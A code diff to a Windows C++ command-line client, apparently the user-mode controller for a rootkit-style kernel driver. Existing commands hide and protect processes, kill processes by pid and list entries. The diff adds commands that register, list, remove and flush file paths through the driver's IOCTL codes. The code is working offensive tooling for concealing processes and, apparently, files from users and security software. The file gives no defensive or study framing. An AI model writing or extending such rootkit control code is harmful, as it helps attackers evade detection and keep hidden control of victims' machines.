@@ -3,6 +3,10 @@
 #include <cstdio>
 #include <cwchar>
 
+#define IOCTL_LIST_FILES            CTL_CODE(0x8000, 0x0E00, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_REGISTER_FILE         CTL_CODE(0x8000, 0x0E01, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_FLUSH_FILES           CTL_CODE(0x8000, 0x0E02, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_REMOVE_FILE           CTL_CODE(0x8000, 0x0E03, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_HIDE_PROCESS          CTL_CODE(0x8000, 0x0E10, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_PROTECT_PROCESS       CTL_CODE(0x8000, 0x0E11, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_LIST_PROCESS_ENTRIES  CTL_CODE(0x8000, 0x0E12, METHOD_BUFFERED, FILE_ANY_ACCESS)
@@ -13,6 +17,12 @@ struct ENTRY_OUTPUT
 	ULONG Count;
 	ULONG Pids[32];
 	UCHAR Flags[32];
+};
+
+struct REGISTER_INPUT
+{
+	ULONG PathBytesLength;
+	WCHAR Path[512];
 };
 
 static DWORD FindByName(const wchar_t* Name)
@@ -48,10 +58,13 @@ int wmain(int argc, wchar_t** argv)
 	DWORD code = 0;
 	ULONG value = 0;
 	DWORD returned = 0;
+	ULONG fileMode = 0;
+	const wchar_t* path = nullptr;
+	ENTRY_OUTPUT output{};
 
 	if (argc < 2)
 	{
-		wprintf(L"Usage: prc.exe [-hp pid | -pp pid | -rp index | -lp | -n name | -k pid]\n");
+		wprintf(L"Usage: prc.exe [-fp path | -fl | -fr idx | -fa | -hp pid | -pp pid | -rp idx | -lp | -n name | -k pid]\n");
 		return 1;
 	}
 
@@ -59,6 +72,9 @@ int wmain(int argc, wchar_t** argv)
 	else if (_wcsicmp(argv[1], L"-pp") == 0 && argc > 2) { code = IOCTL_PROTECT_PROCESS; value = wcstoul(argv[2], nullptr, 10); }
 	else if (_wcsicmp(argv[1], L"-rp") == 0 && argc > 2) { code = IOCTL_REMOVE_PROCESS_ENTRY; value = wcstoul(argv[2], nullptr, 10); }
 	else if (_wcsicmp(argv[1], L"-lp") == 0) { code = IOCTL_LIST_PROCESS_ENTRIES; }
+	else if (_wcsicmp(argv[1], L"-fp") == 0 && argc > 2) { fileMode = 1; path = argv[2]; }
+	else if (_wcsicmp(argv[1], L"-fr") == 0 && argc > 2) { fileMode = 2; value = wcstoul(argv[2], nullptr, 10); }
+	else if (_wcsicmp(argv[1], L"-fa") == 0) { fileMode = 3; }
 	else if (_wcsicmp(argv[1], L"-n") == 0 && argc > 2)
 	{
 		value = FindByName(argv[2]);
@@ -107,11 +123,45 @@ int wmain(int argc, wchar_t** argv)
 		return 3;
 	}
 
-	ENTRY_OUTPUT output{};
+	if (fileMode != 0)
+	{
+		if (fileMode == 1)
+		{
+			REGISTER_INPUT input{};
+			ULONG index = 0;
+
+			input.PathBytesLength = (ULONG)(wcslen(path) * sizeof(WCHAR));
+			wcsncpy_s(input.Path, path, _TRUNCATE);
+
+			if (!DeviceIoControl(device, IOCTL_REGISTER_FILE, &input, sizeof(input), &index, sizeof(index), &returned, nullptr))
+			{
+				wprintf(L"[!] IOCTL failed (%lu)\n", GetLastError());
+				CloseHandle(device);
+				return 4;
+			}
+
+			wprintf(L"[+] Index %lu\n", index);
+			CloseHandle(device);
+			return 0;
+		}
+
+		DWORD fileCode = (fileMode == 2) ? IOCTL_REMOVE_FILE : IOCTL_FLUSH_FILES;
+
+		if (!DeviceIoControl(device, fileCode, &value, sizeof(value), &output, sizeof(output), &returned, nullptr))
+		{
+			wprintf(L"[!] IOCTL failed (%lu)\n", GetLastError());
+			CloseHandle(device);
+			return 4;
+		}
+
+		wprintf(L"[+] Done\n");
+		CloseHandle(device);
+		return 0;
+	}
 
 	if (!DeviceIoControl(device, code, &value, sizeof(value), &output, sizeof(output), &returned, nullptr))
 	{
-		wprintf(L"[!] IOCTL failed (error %lu)\n", GetLastError());
+		wprintf(L"[!] IOCTL failed (%lu)\n", GetLastError());
 		CloseHandle(device);
 		return 4;
 	}
